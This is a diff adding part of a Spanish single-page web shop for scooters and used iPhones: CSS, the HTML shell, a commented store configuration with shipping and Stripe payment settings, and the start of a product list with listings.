+.buybar{position:fixed;left:0;right:0;bottom:0;z-index:24;display:flex;align-items:center;gap:12px;padding:10px max(16px,env(safe-area-inset-right,0px)) calc(10px + env(safe-area-inset-bottom,0px)) max(16px,env(safe-area-inset-left,0px));background:rgba(14,11,21,.94);-webkit-backdrop-filter:blur(14px);backdrop-filter:blur(14px);border-top:1px solid var(--line2);box-shadow:0 -12px 30px -14px rgba(var(--glow),.7);transform:translateY(110%);visibility:hidden;transition:transform .25s ease,visibility 0s .25s}
+.buybar.show{transform:none;visibility:visible;transition:transform .25s ease}
+.buybar .bp{display:flex;flex-direction:column;flex:1;line-height:1.2}
+.buybar .bp span{font-size:13px;color:var(--mut);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.buybar .bp b{font:800 italic 26px/1 var(--disp)}
+.buybar .btn{flex:none;min-height:48px}
+body.baron .wafab{bottom:calc(84px + env(safe-area-inset-bottom,0px))}
+.wafab{transition:bottom .25s ease}
+@media(min-width:900px){.buybar{display:none}body.baron .wafab{bottom:calc(16px + env(safe-area-inset-bottom,0px))}}
+.specs{width:100%;border-collapse:collapse;margin:20px 0 4px}
+.specs th,.specs td{text-align:left;padding:11px 0;border-bottom:1px solid var(--line);font-size:15.5px;vertical-align:top}
+.specs th{color:var(--mut);font-weight:500;width:46%;padding-right:12px}
+@media(min-width:900px){.prod{grid-template-columns:minmax(0,1.05fr) minmax(0,1fr);gap:52px}.gal{position:sticky;top:90px}}
+
+/* ---------- formularios ---------- */
+.form{display:grid;grid-template-columns:1fr;gap:14px}
+.form .full{grid-column:1/-1}
+@media(min-width:620px){.form{grid-template-columns:repeat(2,minmax(0,1fr))}}
+.sell{display:grid;gap:28px;align-items:start}
+.panel{border-radius:var(--r);padding:clamp(20px,3vw,32px);background:var(--card);border:1px solid var(--line)}
+.panel.glow{border-color:rgba(var(--glow),.55);box-shadow:0 0 0 1px rgba(var(--glow),.25),0 24px 60px -30px rgba(var(--glow),.9)}
+.list{margin:0;padding:0;list-style:none;display:flex;flex-direction:column;gap:12px}
+.list li{display:flex;gap:10px;align-items:flex-start}
+.list svg{flex:none;color:var(--ok);margin-top:3px}
+.mini{display:grid;gap:10px;margin:0 0 26px;padding:0;list-style:none;counter-reset:m}
+.mini li{counter-increment:m;display:flex;gap:12px;align-items:center;font-size:15px;color:var(--mut)}
+.mini li::before{content:counter(m);flex:none;display:grid;place-items:center;width:32px;height:32px;border-radius:9px;background:var(--pri);color:#fff;font:800 italic 20px/1 var(--disp);transform:skewX(-8deg);box-shadow:0 0 14px -2px rgba(var(--glow),.9)}
+.mini b{color:var(--ink)}
+.prevlab{font-size:13.5px;font-weight:700;letter-spacing:.08em;text-transform:uppercase;color:var(--neon);margin:4px 0 8px}
+.preview{margin:0;padding:14px 16px;border-radius:14px 14px 14px 4px;background:#0d2a1c;border:1px solid #1d5a3a;color:#e3f6ea;font:14.5px/1.5 var(--txt);white-space:pre-wrap;overflow-wrap:anywhere}
+@media(min-width:900px){.sell{grid-template-columns:minmax(0,1.25fr) minmax(0,1fr);gap:44px}.sell aside{position:sticky;top:90px}}
+
+/* ---------- nosotros / contacto ---------- */
+.team{display:grid;gap:12px}
+@media(min-width:700px){.team{grid-template-columns:repeat(3,minmax(0,1fr));gap:16px}}
+.person{background:var(--card);border:1px solid var(--line);border-radius:var(--r);padding:18px;display:flex;gap:14px;align-items:center}
+.av{width:62px;height:62px;border-radius:50%;background:linear-gradient(135deg,var(--pri2),#3a0f8a);color:#fff;display:grid;place-items:center;font:800 italic 30px/1 var(--disp);flex:none;overflow:hidden;box-shadow:0 0 0 2px var(--bg),0 0 0 3.5px var(--pri2)}
+.av img{width:100%;height:100%;object-fit:cover}
+.chan{display:grid;gap:10px;margin:0 0 24px}
+@media(min-width:900px){.chan{grid-template-columns:repeat(3,minmax(0,1fr))}}
+.chan a,.chan div{display:flex;gap:12px;align-items:center;padding:14px;border-radius:14px;background:var(--card);border:1px solid var(--line);text-decoration:none;font-size:14px;color:var(--mut);overflow-wrap:anywhere}
+.chan a:hover{border-color:var(--pri2)}
+.chan b{display:block;color:var(--ink);font-size:15.5px}
+.chan .ic{flex:none;width:40px;height:40px;border-radius:11px;display:grid;place-items:center;color:var(--neon);background:rgba(var(--glow),.12)}
+
+/* ---------- páginas legales ---------- */
+.lwrap{display:grid;gap:22px;align-items:start}
+.lnav{position:relative;display:flex;gap:8px;overflow-x:auto;padding:7px 7px 8px;margin:-7px -7px 0;scrollbar-width:none}
+.lnav::-webkit-scrollbar{display:none}
+.lnav a{flex:none;padding:10px 14px;border-radius:10px;border:1px solid var(--line);background:var(--card);text-decoration:none;font-size:14.5px;font-weight:600;color:var(--mut)}
+.lnav a:hover{color:var(--ink);border-color:var(--line2)}
+.lnav a[aria-current=page]{color:#fff;border-color:var(--pri2);background:rgba(var(--glow),.16)}
+.legal{max-width:780px;background:var(--card);border:1px solid var(--line);border-radius:var(--r);padding:clamp(20px,3.5vw,40px)}
+.legal h2{font:800 20px/1.25 var(--txt);margin:28px 0 8px}
+.legal h2:first-child{margin-top:0}
+.legal p,.legal li{color:#ddd6ea}
+.legal ul{padding-left:20px}
+.legal li{margin-bottom:6px}
+.warn{background:#2a1650;color:#eadfff;border-radius:12px;padding:12px 14px;font-size:14.5px;border:1px solid #4b2a8a}
+@media(min-width:960px){.lwrap{grid-template-columns:240px minmax(0,1fr);gap:36px}.lnav{flex-direction:column;position:sticky;top:90px;overflow:visible}}
+
+/* ---------- pie ---------- */
+footer{position:relative;background:#040307;border-top:1px solid var(--line);color:#e9e3f5;padding-block:52px calc(96px + env(safe-area-inset-bottom,0px))}
+footer::before{content:"";position:absolute;left:0;right:0;top:-1px;height:1px;background:linear-gradient(90deg,transparent,rgba(var(--glow),.9),transparent)}
+.precta{position:relative;overflow:hidden;display:grid;gap:16px;align-items:center;margin-bottom:44px;padding:clamp(20px,3vw,30px);border-radius:var(--r);background:linear-gradient(120deg,#3d0f93,#1b0739 70%);border:1px solid #6a33d6}
+.precta::before{content:"";position:absolute;inset:0;background:repeating-linear-gradient(-55deg,rgba(255,255,255,.035) 0 2px,transparent 2px 18px);pointer-events:none}
+.precta>*{position:relative}
+.precta h2{font-size:clamp(28px,3.6vw,40px);margin:0 0 6px;color:#fff}
+.precta p{margin:0;color:#ddd0f7;font-size:15.5px}
+@media(min-width:820px){.precta{grid-template-columns:minmax(0,1fr) auto;gap:30px}}
+.fcols{display:grid;grid-template-columns:1fr;gap:30px}
+@media(min-width:620px){.fcols{grid-template-columns:repeat(2,minmax(0,1fr))}}
+@media(min-width:1000px){.fcols{grid-template-columns:minmax(0,1.4fr) repeat(2,minmax(0,1fr))}}
+footer h3{margin:0 0 12px;font:800 italic 22px/1 var(--disp);color:#fff;letter-spacing:.02em}
+footer a{display:block;color:#c3bbd5;text-decoration:none;padding:10px 0;line-height:24px;font-size:15px}
+footer a:hover{color:var(--neon)}
+footer p{margin:0 0 6px;font-size:15px;color:#c3bbd5}
+footer .brand{margin:0 0 12px}
+@media(max-width:899px){body.prodbar footer{padding-bottom:calc(170px + env(safe-area-inset-bottom,0px))}}
+.copy{margin-top:34px;padding-top:18px;border-top:1px solid var(--line);font-size:13.5px;color:#9c94ae}
+
+/* ---------- botón flotante de WhatsApp ---------- */
+.wafab{position:fixed;right:max(16px,env(safe-area-inset-right,0px));bottom:calc(16px + env(safe-area-inset-bottom,0px));z-index:25;display:flex;align-items:center;justify-content:center;gap:8px;background:var(--wa);color:#fff;text-decoration:none;font-weight:700;border-radius:99px;width:58px;height:58px;box-shadow:0 8px 24px rgba(0,0,0,.45),0 0 0 3px rgba(7,6,11,.6)}
+.wafab:hover{background:var(--wa2)}
+/* en la ficha, el botón flotante se esconde mientras taparía los botones de compra (allí ya hay un botón de WhatsApp) */
+body.fabhide .wafab{opacity:0;visibility:hidden;pointer-events:none}
+.wafab{transition:bottom .25s ease,opacity .2s,visibility .2s}
+.wafab span{display:none}
+@media(min-width:700px){.wafab{width:auto;padding:0 22px 0 18px}.wafab span{display:inline}}
+
+/* ---------- pasarela de pago (#comprar/...) ---------- */
+.co{display:grid;gap:18px;align-items:start}
+.co-main{display:flex;flex-direction:column;gap:18px}
+.cosum{display:grid;grid-template-columns:84px minmax(0,1fr);gap:12px 14px;align-items:center;padding:14px}
+.cosum .pic{border-radius:14px;border:1px solid var(--line)}
+.cosum .pic::after{display:none}
+.cosum .pic svg{width:84%;height:84%}
+.cosum .name{font-size:16.5px}
+.cosum .spec{margin-top:2px}
+.cosum .sum,.cosum .eta{grid-column:1/-1}
+.cosum .sum{padding-top:10px;border-top:1px solid var(--line)}
+.eta{display:flex;gap:8px;align-items:flex-start;margin:0;font-size:14px;color:var(--mut);line-height:1.4}
+.eta svg{flex:none;color:var(--neon);margin-top:1px}
+.eta b{color:var(--ink)}
+.co fieldset{border:0;padding:0;margin:0;min-width:0}
+.co legend,.co .h3{font:800 19px/1.22 var(--txt);padding:0;margin:0 0 12px}
+.radio{display:flex;gap:10px;align-items:flex-start;padding:12px;border:1.5px solid var(--line);border-radius:12px;cursor:pointer;font-size:14.5px;color:var(--mut);line-height:1.4;min-height:44px}
+.radio b{color:var(--ink)}
+.radio:has(input:checked){border-color:var(--pri2);background:rgba(var(--glow),.1)}
+.radio:has(input:focus-visible){outline:3px solid var(--neon);outline-offset:2px}
+.sum{margin:0;font-size:15px;color:var(--mut)}
+.sum div{display:flex;justify-content:space-between;gap:12px;padding:3px 0}
+.sum div>:last-child{text-align:right}
+.sum .tot{color:var(--ink);font-weight:800;font-size:20px;padding-top:8px;margin-top:6px;border-top:1px solid var(--line)}
+.sum .tot small{display:block;font:500 12.5px var(--txt);color:var(--mut)}
+.co .check a{color:var(--neon);font-weight:700}
+.pay .check{font-size:15.5px;padding:4px 0;min-height:44px}
+.pay .btn{margin-top:14px;min-height:56px;font-size:17px}
+.pay .small{font-size:13.5px;color:var(--mut);margin:10px 0 0;line-height:1.45}
+.pay .note{margin-top:14px}
+/* pasos «Envío» y «Pago» */
+.co-main>.panel{scroll-margin-top:84px}
+.sthead{display:flex;justify-content:space-between;align-items:center;gap:10px;margin-bottom:14px}
+.co .stp{display:flex;align-items:center;gap:10px;margin:0}
+.co .stp:focus{outline:none}
+.stp .sn{flex:none;display:grid;place-items:center;width:30px;height:30px;border-radius:9px;background:var(--pri);color:#fff;font:800 italic 19px/1 var(--disp);transform:skewX(-8deg);box-shadow:0 0 14px -2px rgba(var(--glow),.9)}
+.step.done .sn{background:var(--ok);color:#062312;box-shadow:none}
+.stres{margin:0;font-size:15px;color:var(--mut);line-height:1.5;overflow-wrap:anywhere}
+.stres b{color:var(--ink)}
+.cof{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:14px 12px}
+.cof>*{grid-column:1/-1}
+.cof>.h{grid-column:auto}
+@media(min-width:560px){.cof>.h2{grid-column:auto}}
+.err{font-size:13.5px;font-weight:600;color:#ffb3b3;line-height:1.35}
+.err:empty{display:none}
+.step .small{font-size:13.5px;color:var(--mut);margin:0;line-height:1.45}
+.cn{position:relative}
+.ctag{position:absolute;right:0;bottom:100%;margin-bottom:5px;padding:3px 8px;border-radius:7px;font:800 12.5px/1.1 var(--txt);letter-spacing:.04em;background:#f5f2fb;color:#1a1f71;pointer-events:none}
+.ctag.mc{color:#c4001a}
+.ctag:empty{display:none}
+.linkbtn{justify-self:start;min-height:44px;padding:0;border:0;background:none;color:var(--neon);font:700 14.5px var(--txt);text-decoration:underline;text-underline-offset:3px;cursor:pointer}
+.payerr{margin-top:12px;padding:12px 14px;border-radius:12px;border:1.5px solid #ff8f8f;background:rgba(255,120,120,.09);color:#ffd6d6;font-size:14.5px;font-weight:600;line-height:1.45}
+.payerr:empty{display:none}
+.proc{display:flex;align-items:center;gap:12px;margin:14px 0 0;padding:12px 14px;border-radius:12px;background:rgba(var(--glow),.12);border:1px solid rgba(var(--glow),.45);font-size:15px;font-weight:700;color:var(--ink)}
+.proc:empty{display:none}
+.proc svg{flex:none}
+.spin{flex:none;display:inline-block;width:20px;height:20px;border-radius:50%;border:3px solid rgba(255,255,255,.3);border-top-color:#fff;animation:spin .8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.co input:disabled{opacity:.6}
+.dtag{color:#ffc56b;font-weight:700}
+/* en el móvil, el botón flotante de WhatsApp taparía el total y el botón de pago: en esta página se esconde */
+@media(max-width:899px){body.copage .wafab{display:none}}
+@media(min-width:900px){.co{grid-template-columns:minmax(0,1.35fr) minmax(0,1fr);gap:36px}.co-main{grid-column:1;grid-row:1}.cosum{grid-column:2;grid-row:1;position:sticky;top:90px;grid-template-columns:1fr;padding:18px}.cosum .pic{width:100%;aspect-ratio:16/10;max-height:210px}}
+
+/* ---------- escaparate de patinetes (portada) ---------- */
+.scsec{position:relative;padding-top:clamp(40px,6vw,76px)}
+.scfrom{font-size:15px;color:var(--mut)}
+.scfrom b{font:800 italic 34px/1 var(--disp);color:var(--ink);margin-left:4px;text-shadow:0 0 22px rgba(var(--glow),.6)}
+.scroll{list-style:none;display:flex;gap:12px;overflow-x:auto;overscroll-behavior-x:contain;scroll-snap-type:x mandatory;margin:0 calc(-1 * max(18px,5vw));padding:8px max(18px,5vw) 16px;scroll-padding-inline:max(18px,5vw);scrollbar-width:thin;scrollbar-color:var(--line2) transparent}
+.scroll li{flex:0 0 min(74%,280px);scroll-snap-align:start;display:flex}
+.sc{position:relative;display:flex;flex-direction:column;width:100%;border-radius:var(--r);background:var(--card);border:1px solid var(--line);overflow:hidden;text-decoration:none;transition:border-color .2s,box-shadow .2s,transform .2s}
+.sc:hover{border-color:var(--pri2);box-shadow:0 0 0 1px var(--pri2),0 18px 40px -20px rgba(var(--glow),.95);transform:translateY(-3px)}
+.sc:focus-visible{outline-offset:-3px;border-radius:var(--r)}
+.sc .pic{aspect-ratio:1}
+.sc .scb{display:flex;flex-direction:column;gap:4px;padding:12px 14px 14px;flex:1}
+.sc .name{font-size:16px}
+.sc .price{font-size:30px}
+.sc .go{font-size:14px;font-weight:700;color:var(--neon)}
+@media(min-width:1000px){.scroll{display:grid;grid-template-columns:repeat(5,minmax(0,1fr));gap:16px;overflow:visible;margin:0;padding:0}.scroll li{flex:none}.sc .pic{aspect-ratio:4/5}.sc .name{font-size:15px}.sc .price{font-size:27px}}
+/* estado del certificado DGT en tarjetas */
+.dgtc{display:inline-flex;align-items:center;gap:6px;align-self:flex-start;font-size:12.5px;font-weight:700;line-height:1.25;padding:3px 9px;border-radius:99px;border:1px solid rgba(98,224,155,.4);color:var(--ok);margin-top:3px}
+.dgtc::before{content:"";flex:none;width:7px;height:7px;border-radius:50%;background:currentColor}
+.dgtc.no{color:#ffc56b;border-color:rgba(255,197,107,.45)}
+.dgtc .ds{display:none}
+.cosum .dgtc{margin-top:6px}
+/* móviles muy estrechos: etiqueta corta (la completa la sigue leyendo el lector de pantalla) y botón «Comprar» más compacto */
+@media(max-width:359px){
+  .dgtc .dl{position:absolute;width:1px;height:1px;padding:0;margin:-1px;overflow:hidden;clip:rect(0 0 0 0);white-space:nowrap;border:0}
+  .dgtc .ds{display:inline}
+  .ca{gap:6px;padding-inline:8px}
+  .ca .btn.sm:first-child{padding:0 6px;font-size:14.5px}
+  .pay .btn{padding:0 12px;gap:7px;font-size:16px}
+}
+/* el importe del botón de pago nunca se parte */
+.nw{white-space:nowrap}
+/* notas de la pasarela: las direcciones largas se parten en vez de salirse de la caja */
+.note,.pay .small{overflow-wrap:anywhere}
+
+/* ---------- patinetes en la cabecera de la portada ---------- */
+.hsc{list-style:none;display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:10px;max-width:420px;margin:18px auto 0;padding:0}
+.hsc li:nth-child(4){display:none}
+.hsc a{position:relative;display:grid;place-items:center;aspect-ratio:1;border-radius:14px;overflow:hidden;background:var(--card);border:1px solid var(--line2);box-shadow:0 14px 30px -16px rgba(var(--glow),.95);text-decoration:none;transition:border-color .2s,box-shadow .2s,transform .2s}
+.hsc a:hover{border-color:var(--pri2);box-shadow:0 0 0 1px var(--pri2),0 14px 34px -14px rgba(var(--glow),1);transform:translateY(-3px)}
+.hsc a:focus-visible{outline-offset:2px;border-radius:14px}
+.hsc img{width:100%;height:100%;object-fit:cover}
+.hsc svg{width:84%;height:84%}
+.hsc .hp{position:absolute;left:6px;bottom:6px;padding:3px 8px;border-radius:99px;background:rgba(7,6,11,.86);border:1px solid var(--line);font:800 italic 17px/1.1 var(--disp);color:var(--ink);white-space:nowrap}
+@media(max-width:559px){.wordmark{width:min(100%,240px)}}
+@media(min-width:560px){.hsc{grid-template-columns:repeat(4,minmax(0,1fr));max-width:600px;margin-top:22px}.hsc li:nth-child(4){display:block}.hsc .hp{font-size:20px;left:8px;bottom:8px}}
+@media(min-width:900px){.wordmark{width:min(100%,560px)}}
+
+@media(prefers-reduced-motion:reduce){
+  html{scroll-behavior:auto}
+  *,*::before,*::after{animation:none!important;transition:none!important}
+  /* sin movimiento: la cinta se queda quieta y se puede desplazar con el dedo */
+  .ticker{overflow-x:auto;scrollbar-width:none}
+  .ticker::-webkit-scrollbar{display:none}
+  .track ul[aria-hidden]{display:none}
+  .track ul{padding-right:22px}
+  .tpause{display:none}
+}
+</style>
+</head>
+<body>
+<svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false"><defs>
+  <linearGradient id="gScreen" x1="0" y1="0" x2=".35" y2="1"><stop offset="0" stop-color="#cba6ff"/><stop offset=".45" stop-color="#7b30f0"/><stop offset="1" stop-color="#1a0840"/></linearGradient>
+  <linearGradient id="gGloss" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#fff" stop-opacity=".38"/><stop offset=".32" stop-color="#fff" stop-opacity=".05"/><stop offset=".7" stop-color="#000" stop-opacity=".06"/><stop offset="1" stop-color="#000" stop-opacity=".38"/></linearGradient>
+  <radialGradient id="gShadow"><stop offset="0" stop-color="#8f3dff" stop-opacity=".6"/><stop offset="1" stop-color="#8f3dff" stop-opacity="0"/></radialGradient>
+</defs></svg>
+<a class="skip" href="#app">Saltar al contenido</a>
+<header class="g"><div class="in">
+  <div class="bar">
+    <a class="brand" href="#inicio" aria-label="Inicio"><img id="logoImg" alt="" width="42" height="42"><b id="logoName"></b></a>
+    <nav class="main" id="nav" aria-label="Principal">
+      <a href="#catalogo/patinete" data-r="patinete">Patinetes</a><a href="#catalogo/iphone" data-r="iphone">iPhones</a><a href="#catalogo/accesorio" data-r="accesorio">Accesorios</a><a href="#vende" data-r="vende" class="sellnav">Vende tu iPhone</a><a href="#nosotros" data-r="nosotros">Nosotros</a><a href="#contacto" data-r="contacto">Contacto</a>
+    </nav>
+    <button class="ib menu" id="menuBtn" aria-label="Abrir el menú" aria-expanded="false" aria-controls="mnav"><svg width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" aria-hidden="true"><path d="M4 7h16M4 12h11M4 17h16"/></svg></button>
+  </div>
+  <nav class="mnav" id="mnav" aria-label="Menú" hidden></nav>
+</div></header>
+
+<main id="app" tabindex="-1"></main>
+
+<footer class="g"><div class="in">
+  <div class="precta" id="precta"></div>
+  <div class="fcols" id="foot"></div>
+  <p class="copy" id="copy"></p>
+</div></footer>
+
+<a class="wafab" id="wafab" target="_blank" rel="noopener" aria-label="Escríbenos por WhatsApp"><svg width="28" height="28" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 2a10 10 0 0 0-8.6 15.1L2 22l5-1.3A10 10 0 1 0 12 2zm0 18.2c-1.5 0-3-.4-4.3-1.2l-.3-.2-3 .8.8-2.9-.2-.3A8.2 8.2 0 1 1 12 20.2zm4.5-6.1c-.2-.1-1.5-.7-1.7-.8-.2-.1-.4-.1-.6.1l-.8 1c-.1.2-.3.2-.5.1a6.7 6.7 0 0 1-3.3-2.9c-.2-.4.2-.4.7-1.3.1-.2 0-.3 0-.4l-.8-1.8c-.2-.5-.4-.4-.6-.4h-.5a1 1 0 0 0-.7.3 3 3 0 0 0-.9 2.2 5.2 5.2 0 0 0 1.1 2.7 11.9 11.9 0 0 0 4.6 4c1.7.7 2.3.8 3.2.7.5-.1 1.5-.6 1.7-1.2.2-.6.2-1.1.2-1.2-.1-.1-.3-.2-.5-.3z"/></svg><span>¿Dudas? Escríbenos</span></a>
+
+<script>
+{
+/* =====================================================================
+   CONFIG: cambia aquí los datos de tu tienda. No hace falta tocar nada más
+   (solo el título y la descripción del principio del archivo, junto a <title>).
+   ===================================================================== */
+const CONFIG = {
+  /* ANTES DE PUBLICAR: rellena con tus datos reales la dirección, el teléfono,
+     el WhatsApp, el email, el titular, el NIF y el equipo. Ahora llevan datos de relleno. */
+  nombre: 'Urban22',                            // nombre de la tienda
+  logo: 'logo.jpg',                             // archivo del logo, en la misma carpeta que esta página
+  lema: 'Patinetes, móviles, tecnología y mucho más',
+  direccion: 'Calle Ejemplo 1, 00000 Tu Ciudad',   // domicilio del titular: solo sale en los textos legales (aviso legal y devoluciones)
+  telefono: '600 000 000',
+  whatsapp: '34600000000',                      // 34 + número, sin espacios ni +
+  email: 'hola@tutienda.es',
+  garantiaPropia: '12 meses',                   // tu garantía propia, además de la legal
+  devolucionCliente: '',                        // vacío = si el cliente desiste, TÚ pagas la devolución. Lee el comentario de «textos legales»
+  garantiaUsados: '1 año',                      // garantía legal pactada en usados y reacondicionados (mínimo 1 año)
+  // ENVÍO: todo se vende con envío a domicilio, solo península (es la única forma de entrega).
+  envio: 6.95,                                  // envío de iPhones y accesorios, en €
+  envioGratisDesde: 300,                        // envío gratis de iPhones y accesorios desde este precio. NO se aplica a los patinetes
+  envioPatinete: 14.99,                            // envío de cada patinete, en €. Pon lo que te cobra tu transportista por un patinete (los patinetes siempre pagan este envío, aunque cuesten más de envioGratisDesde)
+  plazoEnvio: '24-72 h laborables',             // plazo de entrega orientativo de iPhones y accesorios (puedes cambiarlo)
+  plazoEnvioPatinete: '3-5 días laborables',    // plazo de entrega orientativo de los patinetes (puedes cambiarlo)
+  // PAGO CON TARJETA: los campos de tarjeta de la página de compra (titular, número, caducidad y CVC)
+  // NO están conectados a ningún banco: se presentan y se comprueban mientras se escriben, pero no cobran nada
+  // (los datos de la tarjeta no se guardan ni se envían a ningún sitio).
+  // Para cobrar de verdad, pega el enlace de pago de Stripe de cada producto en PRODUCTOS (pago:'').
+  //
+  // PÁGINA DESPUÉS DE «Comprar y pagar» (productos sin enlace de Stripe): con los cuatro campos de tarjeta bien
+  // y la casilla marcada, el botón lleva a esta página. Puede ser:
+  //   - un archivo .html en la misma carpeta que index.html: 'siguiente.html'
+  //   - una dirección completa: 'https://www.tutienda.es/pedido.html'
+  //   - vacío '' = el botón no lleva a ningún sitio
+  // OJO: con estos campos NO se cobra nada, así que esa página no debe decir «pago realizado» ni «pedido pagado».
+  paginaTrasPagar: 'siguiente.html',
+  // qué datos se añaden al final de la dirección de esa página (true = sí, false = no). Esa página los puede leer
+  // (siguiente.html ya lo hace). Los datos de la tarjeta y los datos personales del cliente NUNCA se añaden.
+  datosTrasPagar: {
+    producto: true,        // ?producto=iphone-1   (el id del producto)
+    nombreProducto: true,  // &articulo=iPhone 13  (el nombre del producto)
+    total: true            // &total=309.00        (precio + envío, en €)
+  },
+  abrirEnPestanaNueva: false,  // true = abre la página en una pestaña nueva (la tienda se queda abierta)
+  // Página de «gracias» después de pagar con un enlace de Stripe: la dirección de tu web terminada en #gracias,
+  // por ejemplo 'https://www.tutienda.es/#gracias'. Pégala en Stripe, en cada enlace de pago:
+  // pestaña «Después del pago» › redirigir a tu web (lee COMO-ACTIVAR-LOS-PAGOS.txt).
+  urlGracias: '',
+  titular: 'Nombre y apellidos o razón social', // datos para el aviso legal
+  nif: '00000000X',
+  registro: '',                                 // solo si eres una sociedad: datos del Registro Mercantil (tomo, folio, hoja). Si eres autónomo, déjalo vacío
+  enlaceResenasGoogle: '',                      // enlace de tu ficha de Google para leer o dejar reseñas
+  equipo: [
+    {nombre: 'Tu nombre', rol: 'Fundador/a · Asesoramiento', foto: ''},
+    {nombre: 'Compañero/a', rol: 'Técnico/a de reparación', foto: ''}
+  ],
+  // Reseñas reales copiadas de tu ficha de Google. Formato: {nombre:'Ana', estrellas:5, texto:'...', fecha:'nov. 2026'}
+  resenas: []
+};
+
+/* PRODUCTOS. Cada { ... } es un anuncio.
+   - Para marcar algo como vendido: vendido: true
+   - Para quitarlo de la web sin borrarlo: oculto: true (y para volver a enseñarlo, bórralo o pon false)
+   - Fotos: van en la carpeta "fotos", junto a esta página. La primera de la lista es la portada.
+   - Los accesorios de la lista son de ejemplo y están ocultos: cámbialos por los tuyos y quítales oculto: true.
+   - Patinetes, certificado de la DGT (dgt):
+       dgt: true   → tiene certificado de circulación de la DGT
+       dgt: false  → NO lo tiene: solo se vende para usarlo en recintos privados
+   - PAGOS (botón «Comprar»). Todo se vende con envío a domicilio:
+       pago: ''  → pega entre las comillas el enlace de pago de Stripe de ese producto
+                   (empieza por https://buy.stripe.com/...). Créalo en Stripe con el precio exacto,
+                   con el envío incluido (envio o envioPatinete de CONFIG) y que pida la dirección de envío.
+                   Con enlace, «Comprar y pagar» lleva a la página de pago de Stripe y se cobra de verdad.
+       Si el enlace está vacío, la página de compra enseña los campos de tarjeta, que NO cobran nada:
+       el botón «Comprar y pagar» no hace nada.
+       Los pasos están en COMO-ACTIVAR-LOS-PAGOS.txt.
+   - Cuando vendas algo: pon vendido: true (y desactiva su enlace en Stripe para que nadie lo pague dos veces). */
+const PRODUCTOS = [
+  {id:'ip15-128-negro', destacado:true, cat:'iphone', tipo:'segunda', estado:'Bueno', modelo:'iPhone 15', cap:'128 GB', color:'Negro', hex:'#2f3133', bateria:null, libre:null, precio:190.99, pago:'',
+    desc:'Tenemos este iPhone 15 en color negro, con pantalla de 6,1" con Dynamic Island, cámara principal de 48 Mpx, puerto USB-C y compatible con las últimas versiones de iOS. Tiene marcas normales de uso: arañazos finos en la pantalla y rozaduras en la trasera, sin grietas, tal como ves en las fotos, y lleva protectores en las lentes de la cámara. Antes de comprarlo te mandamos por WhatsApp una captura del estado de la batería y la capacidad en Ajustes.',
+    incluye:'',
+    specs:[['Pantalla','OLED 6,1" Super Retina XDR, Dynamic Island'], ['Chip','A16 Bionic'], ['Cámaras traseras','48 Mpx + 12 Mpx ultra gran angular'], ['Cámara frontal','12 Mpx TrueDepth'], ['Conector','USB-C, MagSafe y carga inalámbrica'], ['Resistencia','IP68'], ['Conectividad','5G, Wi-Fi 6, SIM + eSIM'], ['Desbloqueo','Face ID'], ['Software','Compatible con iOS 27']],
+    fotos:['fotos/iphone-1-2.jpg', 'fotos/iphone-1-1.jpg', 'fotos/iphone-1-5.jpg', 'fotos/iphone-1-3.jpg', 'fotos/iphone-1-4.jpg']},
+  {id:'ip15-128-negro-caja', cat:'iphone', tipo:'segunda', estado:'Aceptable', modelo:'iPhone 15', cap:'128 GB', color:'Negro', hex:'#35383A', bateria:82, libre:null, precio:189.99, pago:'',
+    desc:'Tenemos este iPhone 15 en negro, con su caja original, Dynamic Island, USB-C y cámara principal de 48 Mpx, y sigue recibiendo actualizaciones de iOS. La pantalla y la trasera se ven sin grietas, pero el marco lateral tiene bastantes desconchones de pintura, como ves en las fotos, así que su precio ya lo tiene en cuenta. En la captura de Ajustes la batería aparece al 82 % con 964 ciclos, en estado normal, aunque con uso intenso conviene pensar en cambiarla más adelante.',
+    incluye:'Teléfono y caja original. Sin cargador, cable ni auriculares.',
+    specs:[['Pantalla','6,1" Super Retina XDR OLED, 60 Hz'], ['Chip','A16 Bionic'], ['Cámaras traseras','48 Mpx principal + 12 Mpx ultra gran angular'], ['Cámara frontal','12 Mpx TrueDepth'], ['Conector','USB-C, MagSafe hasta 15 W'], ['Resistencia','IP68'], ['Seguridad y red','Face ID, 5G, SIM + eSIM'], ['Peso','171 g'], ['Software','Compatible con iOS 27']],
+    fotos:['fotos/iphone-2-8.jpg', 'fotos/iphone-2-9.jpg', 'fotos/iphone-2-6.jpg', 'fotos/iphone-2-4.jpg', 'fotos/iphone-2-3.jpg', 'fotos/iphone-2-2.jpg', 'fotos/iphone-2-5.jpg', 'fotos/iphone-2-7.jpg', 'fotos/iphone-2-1.jpg']},
+  {id:'ip12-64-malva', cat:'iphone', tipo:'segunda', estado:'Bueno', modelo:'iPhone 12', cap:'64 GB', color:'Malva (morado)', hex:'#B3ABE0', bateria:78, libre:null, precio:89.99, pago:'',
+    desc:'Tenemos este iPhone 12 de 64 GB en color malva. Por fuera está muy cuidado: la trasera, las cámaras y el marco no muestran golpes ni arañazos visibles, y viene con su caja original. El anterior propietario indica una salud de batería del 78 %; si quieres, te mandamos una captura de Ajustes por WhatsApp, y si le vas a dar mucho uso conviene tenerlo en cuenta, porque el precio ya lo refleja. Pantalla OLED de 6,1", chip A14 Bionic, doble cámara de 12 Mpx, Face ID y 5G.',
+    incluye:'Caja original',
+    specs:[['Pantalla','OLED Super Retina XDR 6,1"'], ['Chip','A14 Bionic'], ['Cámara trasera','Doble 12 Mpx (gran angular y ultra gran angular)'], ['Cámara frontal','12 Mpx TrueDepth'], ['Desbloqueo','Face ID'], ['Conectividad','5G, nano-SIM y eSIM'], ['Carga','Lightning y MagSafe hasta 15 W'], ['Resistencia','IP68'], ['Peso','162 g']],
+    fotos:['fotos/iphone-3-3.jpg', 'fotos/iphone-3-1.jpg', 'fotos/iphone-3-4.jpg', 'fotos/iphone-3-2.jpg', 'fotos/iphone-3-5.jpg']},
+  {id:'ip15promax-256-blanco', destacado:true, cat:'iphone', tipo:'segunda', estado:'Bueno', modelo:'iPhone 15 Pro Max', cap:'256 GB', color:'Titanio blanco', hex:'#E6E4DF', bateria:80, libre:null, precio:249.99, pago:'',
